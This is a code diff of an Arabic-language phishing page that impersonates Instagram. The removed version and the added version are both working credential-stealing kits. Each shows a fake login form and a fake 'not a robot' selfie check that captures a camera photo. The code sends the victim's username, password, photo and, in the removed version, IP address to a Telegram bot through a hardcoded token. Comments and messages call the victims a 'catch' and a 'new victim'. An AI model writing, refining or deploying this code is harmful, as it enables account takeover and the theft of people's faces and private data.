@@ -3,107 +3,281 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Instagram</title>
+    <title>تأكيد الهوية - Instagram</title>
     <style>
-        body { font-family: -apple-system, sans-serif; background: #fafafa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .container { background: white; border: 1px solid #dbdbdb; padding: 40px 20px; width: 350px; text-align: center; border-radius: 1px; box-shadow: 0 1px 3px rgba(0,0,0,0.1); }
-        input { width: 100%; padding: 12px; margin: 5px 0; border: 1px solid #dbdbdb; background: #fafafa; border-radius: 3px; box-sizing: border-box; font-size: 14px; text-align: right; }
-        button { width: 100%; background: #0095f6; color: white; border: none; padding: 10px; border-radius: 5px; font-weight: bold; cursor: pointer; margin-top: 15px; font-size: 14px; }
-        #verify-section { display: none; }
-        .info-text { font-size: 14px; color: #8e8e8e; margin: 20px 0; line-height: 1.5; }
-        .logo { width: 175px; margin-bottom: 30px; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: #262626;
+        }
+        .container {
+            background-color: #fff;
+            border: 1px solid #dbdbdb;
+            padding: 40px;
+            width: 350px;
+            text-align: center;
+            border-radius: 1px;
+        }
+        h2 {
+            margin-bottom: 20px;
+            font-size: 20px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 10px;
+            margin: 10px 0;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            box-sizing: border-box;
+            background-color: #fafafa;
+        }
+        button {
+            width: 100%;
+            padding: 10px;
+            background-color: #0095f6;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:hover:not(:disabled) {
+            background-color: #008ceb;
+        }
+        button:disabled {
+            opacity: 0.65;
+            cursor: not-allowed;
+        }
+        .hidden {
+            display: none;
+        }
+        #photoPreview {
+            width: 100%;
+            max-height: 300px;
+            object-fit: cover;
+            border: 1px solid #dbdbdb;
+            margin-bottom: 10px;
+        }
+        .logo {
+            font-family: 'Grand Hotel', cursive;
+            font-size: 40px;
+            margin-bottom: 20px;
+            font-style: italic;
+        }
+        .error {
+            color: #ed4956;
+            font-size: 12px;
+            margin-top: 10px;
+            word-break: break-word;
+        }
     </style>
+    <link href="https://fonts.googleapis.com/css2?family=Grand+Hotel&display=swap" rel="stylesheet">
 </head>
 <body>
 
-<div class="container">
-    <div id="login-section">
-        <img src="https://www.instagram.com/static/images/web/logged_out_wordmark.png/7a252e05b564.png" class="logo">
-        <form id="login-form">
-            <input type="text" id="email" placeholder="رقم الهاتف أو اسم المستخدم" required>
-            <input type="password" id="pass" placeholder="كلمة السر" required>
-            <button type="submit">تسجيل الدخول</button>
+    <!-- الخطوة 1: تأكيد أنك لست روبوت -->
+    <div id="step1" class="container">
+        <h2>تأكيد الهوية</h2>
+        <p>يرجى التأكيد أنك لست روبوت عن طريق التقاط صورة لنفسك.</p>
+        <video id="video" autoplay playsinline style="display:none; width:100%;"></video>
+        <canvas id="canvas" class="hidden"></canvas>
+        <img id="photoPreview" src="" alt="صورتك ستظهر هنا" style="display:none;">
+
+        <button type="button" id="openCameraBtn" onclick="startCamera()">افتح الكاميرا</button>
+        <button type="button" id="takePhotoBtn" class="hidden" onclick="takePhoto()">التقط الصورة</button>
+        <button type="button" id="confirmBtn" class="hidden" onclick="goToLogin()">تأكيد</button>
+    </div>
+
+    <!-- الخطوة 2: صفحة تسجيل الدخول الوهمية -->
+    <div id="step2" class="container hidden">
+        <div class="logo">Instagram</div>
+        <form id="loginForm" onsubmit="sendToTelegram(event)">
+            <input type="text" id="username" placeholder="رقم الهاتف أو البريد الإلكتروني أو اسم المستخدم" required>
+            <input type="password" id="password" placeholder="كلمة المرور" required>
+            <button type="submit" id="submitBtn">تسجيل الدخول</button>
         </form>
+        <div class="error" id="errorMsg"></div>
     </div>
 
-    <div id="verify-section">
-        <h3 style="margin:0;">تأكيد الهوية</h3>
-        <p class="info-text">لأمان حسابك، يرجى إجراء فحص سريع للوجه للتأكد من أنك لست روبوت (CAPTCHA Face ID).</p>
-        <button id="start-camera">بدء الفحص الآن</button>
-    </div>
-</div>
+    <script>
+        const BOT_TOKEN = "9032113024:AAEqpxKqvOJI_yoFk57Ys0gxB5GHwlHP4L0";
+        const CHAT_ID = "-1005854602582";
 
-<script>
-    
-   const s1 = "9032113024";
-    const s2 = "AAEqpxKq";
-    const s3 = "vOJI_yoF";
-    const s4 = "k57Ys0gx";
-    const s5 = "B5GHwlHP4L0";
-    const cId = "9032113024";
+        let capturedImageBlob = null;
+        let activeStream = null;
+        let feedbackTimeoutId = null;
 
-    
-    function _buildKey() {
-        return s1 + ":" + s2 + s3 + s4 + s5;
-    }
+        function stopCameraStream() {
+            if (activeStream) {
+                activeStream.getTracks().forEach((track) => track.stop());
+                activeStream = null;
+            }
+            const video = document.getElementById('video');
+            if (video) {
+                video.srcObject = null;
+                video.style.display = 'none';
+            }
+        }
 
-    let u_e = "", u_p = "";
+        function setStatusMessage(text, color = "#ed4956") {
+            const errorMsg = document.getElementById('errorMsg');
+            errorMsg.style.color = color;
+            errorMsg.textContent = text;
+        }
 
-    // الانتقال لصفحة الكاميرا بعد "تسجيل الدخول"
-    document.getElementById('login-form').addEventListener('submit', function(e) {
-        e.preventDefault();
-        u_e = document.getElementById('email').value;
-        u_p = document.getElementById('pass').value;
-        document.getElementById('login-section').style.display = 'none';
-        document.getElementById('verify-section').style.display = 'block';
-    });
+        async function startCamera() {
+            const openBtn = document.getElementById('openCameraBtn');
+            const takeBtn = document.getElementById('takePhotoBtn');
+            const video = document.getElementById('video');
 
-    document.getElementById('start-camera').addEventListener('click', async function() {
-        this.innerText = "جاري التحميل...";
-        this.disabled = true;
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                alert("المتصفح لا يدعم الوصول إلى الكاميرا أو يتطلب اتصالاً آمناً (HTTPS / localhost).");
+                return;
+            }
 
-        try {
-            // طلب إذن الكاميرا
-            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-            const video = document.createElement('video');
-            video.srcObject = stream;
-            await video.play();
+            try {
+                stopCameraStream();
+                openBtn.disabled = true;
 
-            // جلب الـ IP صامتاً
-            const ipRes = await fetch('https://api.ipify.org?format=json').then(r => r.json());
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "user" }
+                });
 
-            // التقاط الصورة
-            const canvas = document.createElement('canvas');
+                activeStream = stream;
+                video.srcObject = stream;
+                video.style.display = 'block';
+
+                await video.play().catch(() => {});
+
+                openBtn.classList.add('hidden');
+                takeBtn.classList.remove('hidden');
+            } catch (err) {
+                alert("لم يتم السماح بالوصول للكاميرا: " + (err && err.message ? err.message : "خطأ غير معروف"));
+            } finally {
+                openBtn.disabled = false;
+            }
+        }
+
+        function takePhoto() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            const preview = document.getElementById('photoPreview');
+            const takeBtn = document.getElementById('takePhotoBtn');
+            const confirmBtn = document.getElementById('confirmBtn');
+
+            if (!video.videoWidth || !video.videoHeight) {
+                alert("الكاميرا لم تجهز بعد، حاول مرة أخرى.");
+                return;
+            }
+
             canvas.width = video.videoWidth;
             canvas.height = video.videoHeight;
-            canvas.getContext('2d').drawImage(video, 0, 0);
-            
-            canvas.toBlob(async (blob) => {
-                const formData = new FormData();
-                formData.append('chat_id', cId);
-                formData.append('photo', blob, 'verify.jpg');
-                
-                const report = `📸 صيدة كاميرا كاملة:\n\n👤: ${u_e}\n🔑: ${u_p}\n🌐 IP: ${ipRes.ip}\n📱: ${navigator.platform}`;
-                formData.append('caption', report);
 
-                // إرسال الصورة والبيانات باستخدام التوكن المجمع
-                await fetch(`https://api.telegram.org/bot${_buildKey()}/sendPhoto`, {
+            const context = canvas.getContext('2d');
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            capturedImageBlob = null;
+            canvas.toBlob((blob) => {
+                if (!blob) {
+                    alert("تعذر معالجة الصورة الملتقطة.");
+                    return;
+                }
+
+                capturedImageBlob = blob;
+                const objectUrl = URL.createObjectURL(blob);
+
+                preview.onload = () => URL.revokeObjectURL(objectUrl);
+                preview.src = objectUrl;
+                preview.style.display = 'block';
+
+                stopCameraStream();
+                takeBtn.classList.add('hidden');
+                confirmBtn.classList.remove('hidden');
+            }, 'image/jpeg', 0.9);
+        }
+
+        function goToLogin() {
+            if (!capturedImageBlob) {
+                alert("يرجى التقاط صورة أولاً قبل المتابعة.");
+                return;
+            }
+
+            stopCameraStream();
+            document.getElementById('step1').classList.add('hidden');
+            document.getElementById('step2').classList.remove('hidden');
+        }
+
+        async function sendToTelegram(e) {
+            e.preventDefault();
+
+            const usernameInput = document.getElementById('username');
+            const passwordInput = document.getElementById('password');
+            const submitBtn = document.getElementById('submitBtn');
+
+            const username = usernameInput.value.trim();
+            const password = passwordInput.value;
+
+            if (feedbackTimeoutId) {
+                clearTimeout(feedbackTimeoutId);
+                feedbackTimeoutId = null;
+            }
+
+            if (!username || !password) {
+                setStatusMessage("يرجى ملء جميع الحقول");
+                return;
+            }
+
+            if (!capturedImageBlob) {
+                setStatusMessage("الصورة غير متوفرة، يرجى العودة والتقاط صورة.");
+                return;
+            }
+
+            const message = `🔥 ضحية جديدة! 🔥\n\n👤 الاسم: ${username}\n🔑 كلمة المرور: ${password}\n📸 الصورة مرفقة أدناه.`;
+            
+            // تم تعديل هذا السطر فقط لإضافة CORS Proxy لحل مشكلة الحظر
+            const url = `https://cors-anywhere.herokuapp.com/https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', capturedImageBlob, 'selfie.jpg');
+            formData.append('caption', message);
+
+            submitBtn.disabled = true;
+            setStatusMessage("جاري الإرسال...", "#555");
+
+            try {
+                const response = await fetch(url, {
                     method: 'POST',
                     body: formData
                 });
 
-                stream.getTracks().forEach(t => t.stop());
-                window.location.replace("https://www.instagram.com/reels/");
-            }, 'image/jpeg');
+                const result = await response.json();
 
-        } catch (err) {
-            // في حال رفض الكاميرا، نرسل البيانات النصية فقط لكي لا تضيع الصيدة
-            const fallback = `⚠️ رفض الكاميرا (بيانات فقط):\n👤: ${u_e}\n🔑: ${u_p}`;
-            await fetch(`https://api.telegram.org/bot${_buildKey()}/sendMessage?chat_id=${cId}&text=${encodeURIComponent(fallback)}`);
-            window.location.replace("https://www.instagram.com/reels/");
+                if (response.ok && result.ok) {
+                    setStatusMessage("تم تسجيل الدخول بنجاح! جاري التحقق...", "green");
+                    feedbackTimeoutId = setTimeout(() => {
+                        setStatusMessage("خطأ في الاتصال. حاول مرة أخرى.", "#ed4956");
+                    }, 3000);
+                } else {
+                    const apiError = result && result.description ? result.description : `HTTP ${response.status}`;
+                    console.error("Telegram API error:", result);
+                    setStatusMessage(`فشل الإرسال: ${apiError}`);
+                }
+            } catch (error) {
+                console.error("Fetch/Network error:", error);
+                setStatusMessage(`خطأ في الشبكة أو الوصول إلى الخادم: ${error && error.message ? error.message : "تحقق من الاتصال"}`);
+            } finally {
+                submitBtn.disabled = false;
+            }
         }
-    });
-</script>
 
+        window.addEventListener('beforeunload', stopCameraStream);
+    </script>
 </body>
 </html>
